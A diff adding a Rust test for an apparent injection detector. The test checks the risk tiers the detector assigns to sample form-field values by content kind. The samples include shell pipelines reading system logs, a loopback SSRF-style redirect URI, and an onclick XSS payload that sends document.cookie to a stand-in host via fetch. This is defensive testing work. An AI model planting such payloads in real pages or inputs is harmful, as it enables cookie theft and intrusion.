@@ -426,3 +426,62 @@ fn php_complex_syntax_call() {
         );
     }
 }
+
+/// #166: the business-context rows that had no stated tier, in a form
+/// field, by `ContentKind` (`None`: no finding at any tier). `Plain` keeps
+/// the injection-shaped verdict the engine can justify from the value
+/// alone; the field's declared kind does the rest.
+#[test]
+fn business_context_rows_expected_tiers() {
+    use ContentKind::{Code, Plain, RichText, Url};
+    let low = Engine::new(Config::default().with_decode().with_min_tier(Tier::Low));
+    type Expected = &'static [(ContentKind, Option<Tier>)];
+    let rows: &[(&[u8], Expected)] = &[
+        // A pipeline reading a system log is what an injected command looks
+        // like; only a code/ticket field explains it.
+        (
+            b"cat /var/log/syslog | grep error",
+            &[(Plain, Some(Tier::High)), (RichText, Some(Tier::High)), (Code, Some(Tier::Low))],
+        ),
+        // `echo` with no redirection only prints: a probe, Medium.
+        (
+            b"x = 1; y = 2; echo $x",
+            &[(Plain, Some(Tier::Medium)), (Code, Some(Tier::Low))],
+        ),
+        // Words after the path: a file API would open another file.
+        (
+            b"/etc/nginx/nginx.conf is where the config lives",
+            &[(Plain, Some(Tier::Medium)), (Code, Some(Tier::Low))],
+        ),
+        // RFC 8252 loopback redirect: the same bytes as an SSRF probe. Not
+        // told apart by kind; an OAuth endpoint excludes the field.
+        (
+            b"redirect_uri=http://127.0.0.1:8400/",
+            &[(Plain, Some(Tier::High)), (Url, Some(Tier::High)), (Code, Some(Tier::Low))],
+        ),
+        // A tracking handler calls page code: High in a plain field, Low in
+        // rich text; a handler with a dangerous call stays High there.
+        (
+            b"<a href=\"https://example.com\" onclick=\"track('x')\">link</a>",
+            &[(Plain, Some(Tier::High)), (RichText, Some(Tier::Low)), (Code, Some(Tier::Low))],
+        ),
+        (
+            b"<a href=\"https://example.com\" onclick=\"fetch('//e.example/?'+document.cookie)\">x</a>",
+            &[(Plain, Some(Tier::High)), (RichText, Some(Tier::High))],
+        ),
+    ];
+    let mut wrong = Vec::new();
+    for &(value, kinds) in rows {
+        for &(kind, want) in kinds {
+            let ctx = FieldContext::new(Surface::FormField).with_content_kind(kind);
+            let got = low.detect_field(&ctx, value).map(|d| d.finding.tier);
+            if got != want {
+                wrong.push(format!(
+                    "{:?} as {kind:?}: want {want:?}, got {got:?}",
+                    String::from_utf8_lossy(value)
+                ));
+            }
+        }
+    }
+    assert!(wrong.is_empty(), "{}", wrong.join("\n"));
+}
